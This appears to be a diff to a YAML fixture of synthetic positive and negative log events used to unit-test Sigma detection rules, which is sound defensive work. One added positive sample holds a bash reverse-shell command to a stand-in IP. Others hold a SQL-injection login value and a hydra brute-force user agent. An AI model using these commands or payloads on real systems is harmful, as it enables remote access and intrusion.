@@ -8857,8 +8688,7 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: FALCO_EDR rule='Securityd Memory Read' output=FALCO_SECURITYD_MEM
-      proc_mem_read=true
+    log: FALCO_EDR rule='Securityd Memory Read' output=FALCO_SECURITYD_MEM proc_mem_read=true
   phase3.6024.negative:
     synthetic: true
     timestamp: 1800000000
@@ -8870,8 +8700,7 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    log: FALCO_EDR rule='Process Signal Trap' output=FALCO_IGNORE_INTERRUPT
-      signal_trap_evasion=true
+    log: FALCO_EDR rule='Process Signal Trap' output=FALCO_IGNORE_INTERRUPT signal_trap_evasion=true
   phase3.6025.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9018,8 +8847,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=ListGroups
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=ListGroups actor=arn:aws:iam::123456789012:user/test
   phase3.6037.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9037,8 +8865,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=ListUsers
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=ListUsers actor=arn:aws:iam::123456789012:user/test
   phase3.6038.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9056,8 +8883,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=DescribeRegions
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=DescribeRegions actor=arn:aws:iam::123456789012:user/test
   phase3.6039.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9075,8 +8901,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT console_dashboard_access=true
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT console_dashboard_access=true actor=arn:aws:iam::123456789012:user/test
   phase3.6040.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9094,8 +8919,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=DescribeInstances
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=DescribeInstances actor=arn:aws:iam::123456789012:user/test
   phase3.6041.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9113,8 +8937,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=ListObjects
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=ListObjects actor=arn:aws:iam::123456789012:user/test
   phase3.6042.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9132,8 +8955,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=CreateAccessKey
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=CreateAccessKey actor=arn:aws:iam::123456789012:user/test
   phase3.6043.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9151,8 +8973,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=AttachUserPolicy
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=AttachUserPolicy actor=arn:aws:iam::123456789012:user/test
   phase3.6044.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9170,8 +8991,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=CreateUser
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=CreateUser actor=arn:aws:iam::123456789012:user/test
   phase3.6045.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9189,8 +9009,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT api_automation_burst=true
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT api_automation_burst=true actor=arn:aws:iam::123456789012:user/test
   phase3.6046.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9208,8 +9027,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=InvokeFunction
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=InvokeFunction actor=arn:aws:iam::123456789012:user/test
   phase3.6047.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9227,8 +9045,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=SendCommand
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=SendCommand actor=arn:aws:iam::123456789012:user/test
   phase3.6048.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9246,8 +9063,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=StartSession
-      actor=arn:aws:iam::123456789012:user/test
+    log: CLOUD_AUDIT_ALERT action=StartSession actor=arn:aws:iam::123456789012:user/test
   phase3.6049.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9260,60 +9076,61 @@ events:
   phase3.6050.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    platform: generic
-    channel: firewall
-    hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=SendSSHPublicKey
-      actor=arn:aws:iam::123456789012:user/test
+    Channel: Security
+    EventID: '6416'
+    EventData:
+      DeviceId: USBSTOR\\DISK&VEN_TEST&PROD_STORAGE
+      DeviceDescription: USB Mass Storage Device
+    Message: Sanitized synthetic event for a newly recognized external device.
   phase3.6050.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    platform: generic
-    channel: firewall
-    hostname: cloud-collector
-    log: HEALTHCHECK_OK status=200 service=firewall
+    Channel: Security
+    EventID: '4624'
+    EventData:
+      TargetUserName: test-user
+      LogonType: '2'
+    Message: Sanitized synthetic successful logon event.
   phase3.6051.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    platform: generic
-    channel: firewall
-    hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT unused_region=true
-      actor=arn:aws:iam::123456789012:user/test
+    Channel: Security
+    EventID: '5145'
+    EventData:
+      AccessMask: '0x2'
+      ShareName: \\\\fileserver\\finance
+      RelativeTargetName: staging\\quarterly-data.zip
+    Message: Sanitized synthetic remote-share archive write event.
   phase3.6051.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    platform: generic
-    channel: firewall
-    hostname: cloud-collector
-    log: HEALTHCHECK_OK status=200 service=firewall
+    Channel: Security
+    EventID: '5145'
+    EventData:
+      AccessMask: '0x1'
+      ShareName: \\\\fileserver\\finance
+      RelativeTargetName: reports\\quarterly-data.xlsx
+    Message: Sanitized synthetic ordinary remote-share read event.
   phase3.6052.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    platform: generic
-    channel: firewall
-    hostname: cloud-collector
-    log: CLOUD_AUDIT_ALERT action=AssumeRole
-      actor=arn:aws:iam::123456789012:user/test
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '11'
+    EventData:
+      TargetFilename: E:\autorun.inf
+      Image: C:\Users\Public\copytool.exe
+      ProcessGuid: '{11111111-2222-3333-4444-555555555555}'
+    Message: Sanitized synthetic autorun marker file creation event.
   phase3.6052.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    platform: generic
-    channel: firewall
-    hostname: cloud-collector
-    log: HEALTHCHECK_OK status=200 service=firewall
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '11'
+    EventData:
+      TargetFilename: C:\ProgramData\Vendor\autorun.inf
+      Image: C:\Program Files\Vendor\setup.exe
+      ProcessGuid: '{11111111-2222-3333-4444-555555555556}'
+    Message: Sanitized synthetic installer file creation event.
   phase3.6053.positive:
     synthetic: true
     timestamp: 1800000000
@@ -9322,8 +9139,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: SAAS_AUDIT_ALERT app=confluence
-      actor=arn:aws:iam::123456789012:user/test
+    log: SAAS_AUDIT_ALERT app=confluence actor=arn:aws:iam::123456789012:user/test
   phase3.6053.negative:
     synthetic: true
     timestamp: 1800000000
@@ -9359,8 +9175,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cloud-collector
-    log: SAAS_AUDIT_ALERT forged_saml_assertion=true
-      actor=arn:aws:iam::123456789012:user/test
+    log: SAAS_AUDIT_ALERT forged_saml_assertion=true actor=arn:aws:iam::123456789012:user/test
   phase3.6055.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10191,19 +10006,13 @@ events:
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    platform: generic
-    channel: firewall
-    hostname: integrity-collector
-    log: DLP_OOB_ALERT bluetooth_exfil=true host=prod-node-01
+    log: BROWSER_HIJACK remote_debug_port=true mitre=T1185
   phase3.6100.negative:
     synthetic: true
     timestamp: 1800000000
     source: firewall
     source_type: firewall
-    platform: generic
-    channel: firewall
-    hostname: integrity-collector
-    log: HEALTHCHECK_OK status=200 service=firewall
+    log: BROWSER_LAUNCH remote_debug_port=false
   phase3.6174.positive:
     synthetic: true
     timestamp: 1800000000
@@ -10536,8 +10345,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT acquire_vps=true technique=T1583.003
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT acquire_vps=true technique=T1583.003 feed=alienvault-otx
   phase3.6192.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10555,8 +10363,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT acquire_server=true technique=T1583.004
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT acquire_server=true technique=T1583.004 feed=alienvault-otx
   phase3.6193.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10574,8 +10381,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT acquire_botnet=true technique=T1583.005
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT acquire_botnet=true technique=T1583.005 feed=alienvault-otx
   phase3.6194.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10593,8 +10399,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT acquire_serverless=true technique=T1583.007
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT acquire_serverless=true technique=T1583.007 feed=alienvault-otx
   phase3.6195.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10612,8 +10417,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT acquire_malvertising=true technique=T1583.008
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT acquire_malvertising=true technique=T1583.008 feed=alienvault-otx
   phase3.6123.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10631,8 +10435,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_infra=true technique=T1584
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_infra=true technique=T1584 feed=alienvault-otx
   phase3.6124.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10650,8 +10453,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_dns_server=true technique=T1584.002
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_dns_server=true technique=T1584.002 feed=alienvault-otx
   phase3.6125.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10669,8 +10471,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_vps=true technique=T1584.003
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_vps=true technique=T1584.003 feed=alienvault-otx
   phase3.6126.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10688,8 +10489,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_server=true technique=T1584.004
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_server=true technique=T1584.004 feed=alienvault-otx
   phase3.6127.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10707,8 +10507,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_botnet=true technique=T1584.005
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_botnet=true technique=T1584.005 feed=alienvault-otx
   phase3.6128.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10726,8 +10525,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_web_service=true technique=T1584.006
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_web_service=true technique=T1584.006 feed=alienvault-otx
   phase3.6129.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10745,8 +10543,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_serverless=true technique=T1584.007
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_serverless=true technique=T1584.007 feed=alienvault-otx
   phase3.6130.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10764,8 +10561,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT establish_accounts=true technique=T1585
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT establish_accounts=true technique=T1585 feed=alienvault-otx
   phase3.6131.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10783,8 +10579,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT establish_social_acct=true technique=T1585.001
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT establish_social_acct=true technique=T1585.001 feed=alienvault-otx
   phase3.6132.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10802,8 +10597,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT establish_email_acct=true technique=T1585.002
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT establish_email_acct=true technique=T1585.002 feed=alienvault-otx
   phase3.6133.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10821,8 +10615,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT establish_cloud_acct=true technique=T1585.003
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT establish_cloud_acct=true technique=T1585.003 feed=alienvault-otx
   phase3.6134.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10840,8 +10633,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_accounts=true technique=T1586
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_accounts=true technique=T1586 feed=alienvault-otx
   phase3.6135.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10859,8 +10651,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_social_acct=true technique=T1586.001
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_social_acct=true technique=T1586.001 feed=alienvault-otx
   phase3.6136.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10878,8 +10669,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_email_acct=true technique=T1586.002
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_email_acct=true technique=T1586.002 feed=alienvault-otx
   phase3.6137.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10897,8 +10687,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT compromise_cloud_acct=true technique=T1586.003
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT compromise_cloud_acct=true technique=T1586.003 feed=alienvault-otx
   phase3.6138.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10916,8 +10705,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT develop_capabilities=true technique=T1587
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT develop_capabilities=true technique=T1587 feed=alienvault-otx
   phase3.6139.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10935,8 +10723,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT develop_malware=true technique=T1587.001
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT develop_malware=true technique=T1587.001 feed=alienvault-otx
   phase3.6140.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10954,8 +10741,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT develop_codesign_cert=true technique=T1587.002
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT develop_codesign_cert=true technique=T1587.002 feed=alienvault-otx
   phase3.6141.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10973,8 +10759,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT develop_digital_cert=true technique=T1587.003
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT develop_digital_cert=true technique=T1587.003 feed=alienvault-otx
   phase3.6142.negative:
     synthetic: true
     timestamp: 1800000000
@@ -10992,8 +10777,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT develop_exploits=true technique=T1587.004
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT develop_exploits=true technique=T1587.004 feed=alienvault-otx
   phase3.6143.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11011,8 +10795,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT obtain_capabilities=true technique=T1588
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT obtain_capabilities=true technique=T1588 feed=alienvault-otx
   phase3.6144.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11030,8 +10813,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT obtain_malware=true technique=T1588.001
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT obtain_malware=true technique=T1588.001 feed=alienvault-otx
   phase3.6145.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11049,8 +10831,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT obtain_tool=true technique=T1588.002
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT obtain_tool=true technique=T1588.002 feed=alienvault-otx
   phase3.6146.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11068,8 +10849,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT obtain_codesign_cert=true technique=T1588.003
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT obtain_codesign_cert=true technique=T1588.003 feed=alienvault-otx
   phase3.6147.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11087,8 +10867,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT obtain_digital_cert=true technique=T1588.004
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT obtain_digital_cert=true technique=T1588.004 feed=alienvault-otx
   phase3.6148.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11106,8 +10885,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT obtain_exploits=true technique=T1588.005
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT obtain_exploits=true technique=T1588.005 feed=alienvault-otx
   phase3.6149.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11125,8 +10903,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT obtain_vulnerabilities=true technique=T1588.006
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT obtain_vulnerabilities=true technique=T1588.006 feed=alienvault-otx
   phase3.6150.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11144,8 +10921,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT stage_capabilities=true technique=T1608
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT stage_capabilities=true technique=T1608 feed=alienvault-otx
   phase3.6151.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11163,8 +10939,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT stage_upload_tool=true technique=T1608.002
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT stage_upload_tool=true technique=T1608.002 feed=alienvault-otx
   phase3.6152.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11182,8 +10957,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT stage_install_cert=true technique=T1608.003
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT stage_install_cert=true technique=T1608.003 feed=alienvault-otx
   phase3.6153.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11201,8 +10975,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RESDEV_ALERT acquire_access_broker=true technique=T1650
-      feed=alienvault-otx
+    log: CTI_RESDEV_ALERT acquire_access_broker=true technique=T1650 feed=alienvault-otx
   phase3.6154.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11220,8 +10993,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RECON_ALERT closed_source_intel=true technique=T1597
-      feed=alienvault-otx
+    log: CTI_RECON_ALERT closed_source_intel=true technique=T1597 feed=alienvault-otx
   phase3.6155.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11239,8 +11011,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RECON_ALERT ti_vendor_leak_hit=true technique=T1597.001
-      feed=alienvault-otx
+    log: CTI_RECON_ALERT ti_vendor_leak_hit=true technique=T1597.001 feed=alienvault-otx
   phase3.6156.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11258,8 +11029,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RECON_ALERT purchased_tech_data=true technique=T1597.002
-      feed=alienvault-otx
+    log: CTI_RECON_ALERT purchased_tech_data=true technique=T1597.002 feed=alienvault-otx
   phase3.6157.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11313,8 +11083,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RECON_ALERT network_topology_enum=true technique=T1590.004
-      feed=shodan
+    log: CTI_RECON_ALERT network_topology_enum=true technique=T1590.004 feed=shodan
   phase3.6160.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11422,8 +11191,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RECON_ALERT business_tempo_enum=true technique=T1591.003
-      feed=urlscan
+    log: CTI_RECON_ALERT business_tempo_enum=true technique=T1591.003 feed=urlscan
   phase3.6166.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11477,8 +11245,7 @@ events:
     platform: generic
     channel: firewall
     hostname: cti-collector
-    log: CTI_RECON_ALERT social_media_osint=true technique=T1593.001
-      feed=urlscan
+    log: CTI_RECON_ALERT social_media_osint=true technique=T1593.001 feed=urlscan
   phase3.6169.negative:
     synthetic: true
     timestamp: 1800000000
@@ -11542,6 +11309,517 @@ events:
     channel: firewall
     hostname: voip-pbx
     log: HEALTHCHECK_OK status=200 service=firewall
-version: 1
-description: Synthetic normalized events for Sigma unit tests, including benign
-  near misses; not attack-validation evidence.
+  phase3.5604.whoami_positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '1'
+    EventData:
+      Image: C:\Windows\System32\whoami.exe
+      CommandLine: whoami.exe /all
+    Message: Sanitized synthetic Windows event for rule fixture.
+  web.5213.positive:
+    synthetic: true
+    source_type: web_server
+    platform: generic
+    source_ip: 198.51.100.24
+    url: /login
+    user_agent: hydra/9.5
+    status_code: 401
+    Message: POST /login
+  web.5213.negative:
+    synthetic: true
+    source_type: web_server
+    platform: generic
+    source_ip: 203.0.113.8
+    url: /login
+    user_agent: Mozilla/5.0
+    status_code: 200
+    Message: POST /login
+  web.5214.positive:
+    synthetic: true
+    source_type: web_server
+    platform: generic
+    source_ip: 198.51.100.24
+    url: /api/login
+    user_agent: Mozilla/5.0
+    status_code: 200
+    request_body: '{"username":"admin%27%20--","password":"anything"}'
+    Cookie: lab_session=admin%27%20--
+    Message: POST /api/login
+  web.5214.negative:
+    synthetic: true
+    source_type: web_server
+    platform: generic
+    source_ip: 203.0.113.8
+    url: /api/login
+    user_agent: Mozilla/5.0
+    status_code: 401
+    request_body: '{"username":"admin","password":"wrong"}'
+    Cookie: lab_session=normal-session-token
+    Message: POST /api/login
+  phase3.3002.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: fim
+    platform: linux
+    channel: linux-fim
+    change_type: modified
+    file_path: /etc/passwd
+    log: 'modified: /etc/passwd
+
+      '
+  phase3.3002.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: fim
+    platform: linux
+    channel: linux-fim
+    change_type: modified
+    file_path: /etc/hosts
+    log: 'modified: /etc/hosts
+
+      '
+  phase3.5211.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: '5157'
+    platform: windows
+    SourceIp: 203.0.113.9
+    DestinationPort: '443'
+    DestinationIp: 198.51.100.7
+    Protocol: '6'
+    log: 'EventID: 5157
+
+      SourceIp: 203.0.113.9
+
+      DestinationPort: 443
+
+      DestinationIp: 198.51.100.7
+
+      Protocol: 6
+
+      '
+  phase3.5211.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: '5157'
+    platform: windows
+    SourceIp: 203.0.113.9
+    DestinationIp: 198.51.100.7
+    Protocol: '6'
+    log: 'EventID: 5157
+
+      SourceIp: 203.0.113.9
+
+      DestinationIp: 198.51.100.7
+
+      Protocol: 6
+
+      '
+  phase3.5212.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source_type: suricata_alert
+    AlertSignature: ET SCAN Nmap SYN
+    AlertCategory: Scan
+    SourceIp: 203.0.113.9
+    DestinationIp: 198.51.100.7
+    log: 'AlertSignature: ET SCAN Nmap SYN
+
+      AlertCategory: Scan
+
+      SourceIp: 203.0.113.9
+
+      DestinationIp: 198.51.100.7
+
+      '
+  phase3.5212.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source_type: suricata_alert
+    AlertSignature: ET POLITY routine traffic
+    AlertCategory: Informational
+    SourceIp: 203.0.113.9
+    DestinationIp: 198.51.100.7
+    log: 'AlertSignature: ET POLITY routine traffic
+
+      AlertCategory: Informational
+
+      SourceIp: 203.0.113.9
+
+      DestinationIp: 198.51.100.7
+
+      '
+  phase3.1001.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auth
+    log: 'Failed password for demo from 192.0.2.10 port 52222 ssh2
+
+      '
+  phase3.1001.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auth
+    log: 'Accepted publickey for demo from 192.0.2.10 port 52222 ssh2
+
+      '
+  phase3.1002.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auth
+    log: 'Invalid user guest from 192.0.2.11 port 52223
+
+      '
+  phase3.1002.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auth
+    log: 'Accepted publickey for guest from 192.0.2.11 port 52223 ssh2
+
+      '
+  phase3.1003.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auth
+    log: 'Accepted publickey for root from 192.0.2.12 port 52224 ssh2
+
+      '
+  phase3.1003.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auth
+    log: 'Accepted publickey for demo from 192.0.2.12 port 52224 ssh2
+
+      '
+  phase3.2002.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auth
+    log: 'sudo: 3 incorrect password attempts
+
+      '
+  phase3.2002.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auth
+    log: 'sudo: demo : TTY=pts/0 ; PWD=/home/demo ; USER=root ; COMMAND=/usr/bin/id
+
+      '
+  phase3.4001.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: process
+    platform: linux
+    channel: linux-process
+    log: 'bash -c ''bash -i >& /dev/tcp/192.0.2.13/4444 0>&1''
+
+      '
+  phase3.4001.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: process
+    platform: linux
+    channel: linux-process
+    log: 'bash -c ''printf hello''
+
+      '
+  phase3.4002.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: process
+    platform: linux
